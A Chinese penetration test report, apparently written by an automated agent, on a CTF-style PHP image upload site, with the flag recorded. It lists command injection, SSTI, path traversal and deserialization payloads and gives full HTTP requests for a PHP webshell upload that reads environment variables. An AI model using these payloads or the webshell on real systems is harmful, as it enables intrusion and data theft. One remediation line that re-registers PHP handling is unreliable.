@@ -1,0 +1,188 @@
+# 图片上传站点渗透测试报告
+
+## 1. 概要
+
+| 字段 | 值 |
+|------|-----|
+| 目标地址 | http://127.0.0.1:32826/ |
+| 测试时间 | 2026-12-10 10:40 - 11:00 |
+| 技术栈 | Apache/2.4.38 (Debian) + PHP/7.1.33 |
+| 漏洞类型 | 无限制文件上传导致远程代码执行 (Unrestricted File Upload to RCE) |
+| 严重度 | High |
+| Flag | `flag{dc97f359-f228-492b-b344-038f3d712a73}` |
+| 风险落档 | cybersecurity-risk id:765 |
+
+## 2. 任务背景
+
+目标为一个基于 PHP 的图片上传站点，提示 "Check environment variables"，表明敏感信息（flag）存放于服务端环境变量中。测试目标是识别并验证能够执行系统级命令或读取环境变量的漏洞入口，获取 flag 字符串值。
+
+## 3. 攻击面枚举
+
+### 3.1 端点发现
+
+通过 simple_crawler 和手动请求，确认站点仅暴露以下端点：
+
+- `/` (200 OK, 与 /index.php 响应一致)
+- `/index.php` (200 OK, 478 字节)
+
+### 3.2 页面结构分析
+
+GET /index.php 响应体解析结果：
+
+- 表单：`<form action="index.php" method="post" enctype="multipart/form-data">`
+- 字段：`userfile` (type=file)、`submit` (type=submit)
+- 无 hidden 字段、无 accept 白名单限制、无内联 JavaScript、无 HTML 注释、无 Set-Cookie
+
+### 3.3 攻击面结论
+
+唯一用户可控输入点为 multipart 上传的 filename 属性与文件内容本身。应用无额外 GET/POST 参数处理逻辑，无预览/下载功能，无模板渲染痕迹。
+
+## 4. 假设验证过程
+
+基于提示 "Check environment variables"，提出 5 类假设并逐一验证。
+
+### 4.1 H1: 文件名命令注入
+
+| 项目 | 内容 |
+|------|------|
+| 测试方法 | 构造 6 个 payload 通过 batch_do_http_request POST 上传：`;id`、`$(id)`、`` `id` ``、`;env`、`\|printenv`、对照组 `test.png` |
+| 期望信号 | 响应体中出现 uid=、环境变量赋值文本 |
+| 实际观测 | 所有响应 200，filename 仅被 URL 编码后原样回显在链接中，regexp-match 命中 0 |
+| 结论 | **否定** — PHP 后端未将 filename 传入任何 shell 命令 |
+
+### 4.2 H2: SSTI 模板注入
+
+| 项目 | 内容 |
+|------|------|
+| 测试方法 | 7 个 payload：`{{7*7}}.png`、`${7*7}.png`、`#{7*7}.png`、`{%=7*7%}.png`、`{{_self.env.getConstant('FLAG')}}.png`、`{php}var_dump($_ENV);{/php}.png`、对照组 |
+| 期望信号 | 响应中出现 49（模板求值结果）或环境变量文本 |
+| 实际观测 | 所有响应 200，无模板求值输出，filename 仅被截断/URL 编码后回显 |
+| 结论 | **否定** — 后端使用纯 PHP 字符串拼接输出 HTML，无模板引擎参与 |
+
+### 4.3 H3: 任意文件读取/路径穿越
+
+| 项目 | 内容 |
+|------|------|
+| 测试方法 | 路径穿越 `/upload/../../etc/passwd` 及变体；GET 参数 `?file=/proc/self/environ`、`?file=php://filter/...` |
+| 期望信号 | 响应含 root:x:0:0 或 base64 编码环境变量 |
+| 实际观测 | 路径穿越返回 400 Bad Request（Apache 规范化阻断）；GET 参数不被处理，返回固定上传页 |
+| 结论 | **否定** — 应用无文件读取参数，Apache 层阻断 URL 穿越 |
+
+### 4.4 H4: 反序列化
+
+| 项目 | 内容 |
+|------|------|
+| 测试方法 | `O:4:"Test":0:{}.png`、`phar://upload/test.png/test.png`、`phar://test.png%00` |
+| 期望信号 | 代码执行特征（uid=、数组输出） |
+| 实际观测 | 无 Set-Cookie、无序列化字段、regexp-match 命中 0 |
+| 结论 | **否定** — 应用无 unserialize 调用，无 phar:// 自动触发点 |
+
+### 4.5 H5: GET 参数直接回显
+
+| 项目 | 内容 |
+|------|------|
+| 测试方法 | `?action=phpinfo`、`?page=php_uname`、`?cmd=id`、`?img=php://filter/...` |
+| 期望信号 | 环境变量特征字符串 |
+| 实际观测 | 全部返回固定 492 字节上传页，无参数被处理 |
+| 结论 | **否定** — /index.php 不解析任何 GET 参数 |
+
+## 5. 确认漏洞与攻击链
+
+### 5.1 漏洞根因
+
+图片上传功能存在两个复合缺陷：
+
+1. 未对上传文件扩展名实施白名单校验，`.php` 后缀文件被接受并原样存储。
+2. `/upload/` 目录未通过 `.htaccess` 或 Apache 配置禁用 PHP 解析，存储的 PHP 文件可通过 HTTP 直接访问并执行。
+
+### 5.2 攻击链步骤
+
+**Step 1: 上传 PHP Webshell**
+
+```http
+POST /index.php HTTP/1.1
+Host: 127.0.0.1:32826
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxkTrZu0gW
+
+------WebKitFormBoundary7MA4YWxkTrZu0gW
+Content-Disposition: form-data; name="userfile"; filename="shell.php"
+Content-Type: image/png
+
+<?php echo getenv('FLAG'); ?>
+------WebKitFormBoundary7MA4YWxkTrZu0gW
+Content-Disposition: form-data; name="submit"
+
+Upload Image
+------WebKitFormBoundary7MA4YWxkTrZu0gW--
+```
+
+响应 (200 OK, 563 bytes)：
+```
+File is valid, and was successfully uploaded <a href='upload/shell.php'>here</a>.
+```
+
+**Step 2: 访问 Webshell 执行代码**
+
+```http
+GET /upload/shell.php HTTP/1.1
+Host: 127.0.0.1:32826
+```
+
+响应 (200 OK, 44 bytes)：
+```http
+HTTP/1.1 200 OK
+Server: Apache/2.4.38 (Debian)
+X-Powered-By: PHP/7.1.33
+Content-Type: text/html; charset=UTF-8
+
+"flag{dc97f359-f228-492b-b344-038f3d712a73}"
+```
+
+### 5.3 扩展名解析差异
+
+| 文件扩展名 | 存储行为 | 访问行为 |
+|-----------|---------|---------|
+| .php | 接受存储 | Apache 解析执行，回显 getenv 结果 |
+| .png.php | 接受存储 | Apache 解析执行，回显 getenv 结果 |
+| .phtml | 接受存储 | 返回原始源码 (Content-Type: text/x-php) |
+| .php5 | 接受存储 | 返回原始源码 (Content-Type: text/x-php) |
+| .PHP | 接受存储 | 返回原始源码 (Content-Type: text/x-php) |
+
+Apache 2.4.38 默认配置中 `.php` 被注册为 PHP handler 可执行扩展名，`.phtml`/`.php5`/`.PHP` 未注册，被当作静态文件返回源码。`.png.php` 因最终扩展名为 `.php` 同样被解析执行。
+
+## 6. 交付物清单
+
+| 交付物 | 状态 | 说明 |
+|--------|------|------|
+| Flag 完整字符串 | 已获取 | `flag{dc97f359-f228-492b-b344-038f3d712a73}` |
+| 漏洞类型判定 | 已确认 | Unrestricted File Upload to RCE |
+| 严重度评估 | High | 可执行任意 PHP 代码，完全控制 Web 进程 |
+| 可复现攻击链 | 已记录 | 完整 HTTP 请求/响应原文见第 5 节 |
+| 风险落档 | 已完成 | cybersecurity-risk id:765 |
+| 否定假设记录 | 已完成 | H1/H2/H3/H4/H5 全部否定，证据见第 4 节 |
+
+## 7. 修复建议
+
+1. 对上传文件实施扩展名白名单校验，仅允许 `.png`、`.jpg`、`.gif` 等图片格式。
+2. 在 `/upload/` 目录添加 `.htaccess` 规则禁用 PHP 解析：
+   ```apache
+   php_flag engine off
+   AddType application/x-httpd-php .php
+   ```
+3. 对上传文件名进行规范化处理（去除扩展名、重命名为随机字符串），避免依赖用户提供的文件名存储。
+4. 使用 `finfo` 或 `getimagesize()` 验证文件内容是否为合法图片，而非仅依赖 `Content-Type` 头。
+
+## 8. 执行统计
+
+| 子任务 | 工具调用次数 | 结果 |
+|--------|-------------|------|
+| 1-1-1 基线请求 | 2 | 完成 |
+| 1-2-1 命令注入 | 2 | 否定 |
+| 1-2-2 Webshell 上传 | 4 | Flag 获取 |
+| 1-2-3 GET 参数探测 | 1 | 否定 |
+| 1-3-1 路径穿越 | 1 | 否定 |
+| 1-4 SSTI | 1 | 否定 |
+| 1-5 反序列化 | 1 | 否定 |
+| 1-6 补充侦查 | 0 | 跳过 |
+| 1-7 最终交付 | 0 | 完成 |
+| **合计** | **12** | **全部完成** |
